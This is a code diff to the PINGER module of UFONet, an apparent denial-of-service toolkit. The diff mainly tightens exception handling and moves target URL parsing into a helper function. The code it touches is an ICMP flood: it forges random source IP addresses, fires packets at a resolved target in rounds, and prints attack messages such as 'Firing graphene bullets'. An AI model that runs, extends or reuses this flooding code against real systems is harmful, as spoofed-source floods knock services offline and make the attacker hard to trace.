@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
 try:
@@ -38,30 +39,25 @@ def pingerize(ip, sport, rounds):
             IP_p.src = randIP()
             try:
                 IP_p.dst = ip
-            except:
+            except Exception:
                 print("[Error] [AI] [PINGER] Imposible to resolve IP from 'target' -> [Aborting!]\n")
                 break
             try:
                 send(IP_p/ICMP(), verbose=0)
                 print("[Info] [AI] [PINGER] Firing 'graphene bullets' ["+str(n)+"] -> [SHOOTING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except Exception:
                 print("[Error] [AI] [PINGER] Failed to engage with 'graphene bullets' ["+str(n)+"]")
-    except:
+    except Exception:
         print("[Error] [AI] [PINGER] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class PINGER(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] ICMP (PINGER) is ready to fire: [" , rounds, "graphene bullets ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            sport = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            sport = 443
+        target, sport = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -70,7 +66,7 @@ class PINGER(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [PINGER] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
